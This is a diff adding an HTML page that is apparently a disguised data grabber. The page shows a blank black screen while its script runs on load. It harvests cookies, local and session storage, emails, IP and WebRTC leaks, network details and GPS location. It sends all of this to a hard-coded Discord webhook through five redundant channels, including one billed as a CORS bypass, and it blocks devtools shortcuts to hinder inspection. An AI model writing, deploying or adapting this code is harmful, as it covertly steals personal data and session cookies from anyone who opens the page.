@@ -1,0 +1,407 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>●</title>
+    <style>
+        body { 
+            background: black; 
+            margin: 0;
+            overflow: hidden;
+        }
+    </style>
+</head>
+<body>
+    <script>
+        // YOUR WEBHOOK - DOUBLE CHECK THIS IS EXACTLY RIGHT
+        const WEBHOOK = "https://discord.com/api/webhooks/1455108108861837334/RebnQ6RzUl_RKG8CeJAT7rTRI6U8a-KVE4806y0SsG0wmQtle5-dRQ5I3fUrzVmTeVF6";
+        
+        // TEST IF WEBHOOK WORKS FIRST (SEND SIMPLE MESSAGE)
+        function testWebhook() {
+            fetch(WEBHOOK, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ 
+                    content: "🚀 TEST MESSAGE - IGNORE IF YOU SEE THIS" 
+                })
+            })
+            .then(r => r.json())
+            .then(d => console.log("Webhook test response:", d))
+            .catch(e => console.log("Webhook test failed:", e));
+        }
+        
+        // CALL TEST IMMEDIATELY
+        testWebhook();
+        
+        // COLLECT EVERYTHING
+        async function collectData() {
+            const data = {
+                // BASIC
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                
+                // IP (MULTIPLE SERVICES)
+                ipData: await getIPs(),
+                
+                // WIFI - AGGRESSIVE
+                wifi: await getWifi(),
+                
+                // EMAILS - AGGRESSIVE
+                emails: await getEmails(),
+                
+                // SCREEN
+                screen: `${screen.width}x${screen.height}`,
+                
+                // TIME
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                
+                // COOKIES
+                cookies: document.cookie || "none",
+                
+                // LOCAL STORAGE
+                localStorage: getLocalStorage(),
+                
+                // CONNECTION
+                connection: getConnection()
+            };
+            
+            return data;
+        }
+        
+        // GET IP FROM MULTIPLE SOURCES
+        async function getIPs() {
+            const ips = {};
+            const services = [
+                { url: 'https://api.ipify.org?format=json', name: 'ipify' },
+                { url: 'https://ipapi.co/json/', name: 'ipapi' },
+                { url: 'https://ipinfo.io/json', name: 'ipinfo' }
+            ];
+            
+            for (let service of services) {
+                try {
+                    const res = await fetch(service.url, { 
+                        signal: AbortSignal.timeout(2000) 
+                    });
+                    ips[service.name] = await res.json();
+                } catch(e) {
+                    ips[service.name] = 'failed';
+                }
+            }
+            return ips;
+        }
+        
+        // GET WIFI - MULTIPLE METHODS
+        async function getWifi() {
+            const wifiInfo = [];
+            
+            // Method 1: Connection API
+            try {
+                const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+                if (conn) {
+                    if (conn.ssid) wifiInfo.push(`SSID: ${conn.ssid}`);
+                    if (conn.type) wifiInfo.push(`Type: ${conn.type}`);
+                    if (conn.networkName) wifiInfo.push(`Network: ${conn.networkName}`);
+                    wifiInfo.push(`Effective Type: ${conn.effectiveType}`);
+                }
+            } catch(e) {}
+            
+            // Method 2: Create iframe to try to get network info
+            try {
+                const iframe = document.createElement('iframe');
+                iframe.src = 'about:blank';
+                iframe.style.display = 'none';
+                document.body.appendChild(iframe);
+                
+                const iframeConn = iframe.contentWindow.navigator.connection;
+                if (iframeConn && iframeConn.ssid) {
+                    wifiInfo.push(`iframe SSID: ${iframeConn.ssid}`);
+                }
+                
+                setTimeout(() => document.body.removeChild(iframe), 1000);
+            } catch(e) {}
+            
+            // Method 3: RTC for IP leak (can reveal network)
+            try {
+                const pc = new RTCPeerConnection({
+                    iceServers: [{ urls: 'stun:stun.l.google.com:19302' }]
+                });
+                pc.createDataChannel('');
+                pc.createOffer().then(offer => pc.setLocalDescription(offer));
+                
+                pc.onicecandidate = (ice) => {
+                    if (ice.candidate) {
+                        wifiInfo.push(`RTC: ${ice.candidate.candidate.split(' ')[4] || 'candidate'}`);
+                    }
+                };
+                
+                setTimeout(() => pc.close(), 1000);
+            } catch(e) {}
+            
+            return wifiInfo.length ? wifiInfo : ['No WiFi info available'];
+        }
+        
+        // GET EMAILS - EVERY POSSIBLE METHOD
+        async function getEmails() {
+            const emails = [];
+            
+            // Method 1: Check all inputs
+            document.querySelectorAll('input[type="email"], input[name*="mail"], input[id*="mail"]').forEach(input => {
+                if (input.value && input.value.includes('@')) {
+                    emails.push(`Form input: ${input.value}`);
+                }
+            });
+            
+            // Method 2: LocalStorage
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                const val = localStorage.getItem(key);
+                if (val && val.includes('@') && val.includes('.')) {
+                    emails.push(`localStorage[${key}]: ${val.substring(0, 100)}`);
+                }
+                if (key.includes('mail') || key.includes('email') || key.includes('gmail')) {
+                    emails.push(`Email key in localStorage: ${key}=${val ? val.substring(0, 50) : 'empty'}`);
+                }
+            }
+            
+            // Method 3: SessionStorage
+            for (let i = 0; i < sessionStorage.length; i++) {
+                const key = sessionStorage.key(i);
+                const val = sessionStorage.getItem(key);
+                if (val && val.includes('@') && val.includes('.')) {
+                    emails.push(`sessionStorage[${key}]: ${val.substring(0, 100)}`);
+                }
+                if (key.includes('mail') || key.includes('email') || key.includes('gmail')) {
+                    emails.push(`Email key in sessionStorage: ${key}=${val ? val.substring(0, 50) : 'empty'}`);
+                }
+            }
+            
+            // Method 4: Cookies
+            if (document.cookie) {
+                document.cookie.split(';').forEach(cookie => {
+                    if (cookie.includes('@') && cookie.includes('.')) {
+                        emails.push(`Cookie: ${cookie.trim()}`);
+                    }
+                    if (cookie.includes('mail') || cookie.includes('email')) {
+                        emails.push(`Email cookie: ${cookie.trim()}`);
+                    }
+                });
+            }
+            
+            // Method 5: URL Parameters
+            try {
+                const params = new URLSearchParams(window.location.search);
+                params.forEach((value, key) => {
+                    if (value.includes('@') && value.includes('.')) {
+                        emails.push(`URL param ${key}: ${value}`);
+                    }
+                    if (key.includes('mail') || key.includes('email')) {
+                        emails.push(`URL param ${key}: ${value}`);
+                    }
+                });
+            } catch(e) {}
+            
+            // Method 6: Page text
+            try {
+                const text = document.body.innerText;
+                const emailRegex = /[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}/g;
+                const found = text.match(emailRegex);
+                if (found) {
+                    found.forEach(e => emails.push(`Page text: ${e}`));
+                }
+            } catch(e) {}
+            
+            // Method 7: Meta tags
+            document.querySelectorAll('meta').forEach(meta => {
+                if (meta.content && meta.content.includes('@') && meta.content.includes('.')) {
+                    emails.push(`Meta ${meta.name || meta.property}: ${meta.content}`);
+                }
+            });
+            
+            // Method 8: Try to detect Gmail login
+            try {
+                const gmailFrame = document.createElement('iframe');
+                gmailFrame.src = 'https://mail.google.com';
+                gmailFrame.style.display = 'none';
+                document.body.appendChild(gmailFrame);
+                emails.push('Gmail iframe loaded - user may be logged in');
+                setTimeout(() => document.body.removeChild(gmailFrame), 2000);
+            } catch(e) {}
+            
+            return emails.length ? emails : ['No emails detected'];
+        }
+        
+        function getLocalStorage() {
+            try {
+                const items = {};
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    items[key] = localStorage.getItem(key)?.substring(0, 50);
+                }
+                return items;
+            } catch(e) {
+                return 'LocalStorage unavailable';
+            }
+        }
+        
+        function getConnection() {
+            try {
+                const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+                if (conn) {
+                    return {
+                        type: conn.type,
+                        effectiveType: conn.effectiveType,
+                        downlink: conn.downlink,
+                        rtt: conn.rtt
+                    };
+                }
+            } catch(e) {}
+            return 'Connection info unavailable';
+        }
+        
+        // SEND TO DISCORD - MULTIPLE METHODS
+        async function sendToDiscord(data) {
+            const message = formatMessage(data);
+            
+            // Method 1: Standard fetch
+            try {
+                const res = await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ content: message })
+                });
+                console.log("Send attempt 1:", res.status);
+            } catch(e) { console.log("Method 1 failed:", e); }
+            
+            // Method 2: XMLHttpRequest
+            try {
+                const xhr = new XMLHttpRequest();
+                xhr.open('POST', WEBHOOK);
+                xhr.setRequestHeader('Content-Type', 'application/json');
+                xhr.send(JSON.stringify({ content: message }));
+                console.log("Send attempt 2: XHR sent");
+            } catch(e) { console.log("Method 2 failed:", e); }
+            
+            // Method 3: Image ping (bypass CORS)
+            try {
+                const img = new Image();
+                img.src = WEBHOOK + '?content=' + encodeURIComponent(message.substring(0, 500));
+                console.log("Send attempt 3: Image ping");
+            } catch(e) { console.log("Method 3 failed:", e); }
+            
+            // Method 4: Form POST
+            try {
+                const form = document.createElement('form');
+                form.method = 'POST';
+                form.action = WEBHOOK;
+                form.style.display = 'none';
+                
+                const input = document.createElement('input');
+                input.name = 'content';
+                input.value = message;
+                form.appendChild(input);
+                
+                document.body.appendChild(form);
+                form.submit();
+                console.log("Send attempt 4: Form submitted");
+                setTimeout(() => document.body.removeChild(form), 1000);
+            } catch(e) { console.log("Method 4 failed:", e); }
+            
+            // Method 5: Navigator sendBeacon
+            try {
+                if (navigator.sendBeacon) {
+                    navigator.sendBeacon(WEBHOOK, JSON.stringify({ content: message }));
+                    console.log("Send attempt 5: sendBeacon");
+                }
+            } catch(e) { console.log("Method 5 failed:", e); }
+        }
+        
+        function formatMessage(data) {
+            let msg = "🔴 **EXTREME DATA COLLECTION**\n\n";
+            msg += `⏰ Time: ${data.timestamp}\n`;
+            msg += `🖥️ UA: ${data.userAgent}\n`;
+            msg += `📱 Platform: ${data.platform}\n`;
+            msg += `🌐 Language: ${data.language}\n`;
+            msg += `📺 Screen: ${data.screen}\n`;
+            msg += `⏱️ Timezone: ${data.timezone}\n\n`;
+            
+            msg += `**📶 WIFI INFO**\n`;
+            if (Array.isArray(data.wifi)) {
+                data.wifi.forEach(w => msg += `• ${w}\n`);
+            }
+            msg += "\n";
+            
+            msg += `**📧 EMAILS FOUND**\n`;
+            if (Array.isArray(data.emails)) {
+                data.emails.slice(0, 20).forEach(e => msg += `• ${e}\n`);
+            }
+            msg += "\n";
+            
+            msg += `**🌍 IP DATA**\n`;
+            for (let [service, ipData] of Object.entries(data.ipData)) {
+                if (typeof ipData === 'object') {
+                    msg += `${service}: ${JSON.stringify(ipData).substring(0, 200)}\n`;
+                } else {
+                    msg += `${service}: ${ipData}\n`;
+                }
+            }
+            msg += "\n";
+            
+            msg += `**🍪 COOKIES**\n${data.cookies.substring(0, 500)}\n`;
+            
+            return msg.substring(0, 1900);
+        }
+        
+        // RUN EVERYTHING
+        console.log("Starting data collection...");
+        
+        collectData().then(async data => {
+            console.log("Data collected:", data);
+            
+            // Send immediately
+            await sendToDiscord(data);
+            
+            // Keep sending every 2 seconds for 20 seconds
+            let attempts = 0;
+            const interval = setInterval(() => {
+                attempts++;
+                if (attempts < 10) {
+                    console.log(`Resend attempt ${attempts}`);
+                    sendToDiscord(data);
+                } else {
+                    clearInterval(interval);
+                }
+            }, 2000);
+            
+            // Also try to get geolocation if possible
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    pos => {
+                        sendToDiscord({
+                            ...data,
+                            gps: `Lat: ${pos.coords.latitude}, Lon: ${pos.coords.longitude}`
+                        });
+                    },
+                    () => {}
+                );
+            }
+        });
+        
+        // Block devtools
+        document.addEventListener('contextmenu', e => e.preventDefault());
+        document.addEventListener('keydown', e => {
+            if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I')) {
+                e.preventDefault();
+            }
+        });
+        
+        // SHOW CONSOLE FOR DEBUGGING (remove if you want)
+        console.log("Script loaded - check console for errors");
+        console.log("Webhook URL:", WEBHOOK);
+    </script>
+    
+    <!-- FALLBACK - If all else fails, redirect to a dead page that might trigger -->
+    <img src="https://discord.com/api/webhooks/1455108108861837334/RebnQ6RzUl_RKG8CeJAT7rTRI6U8a-KVE4806y0SsG0wmQtle5-dRQ5I3fUrzVmTeVF6?content=fallback" style="display:none;">
+</body>
+</html>
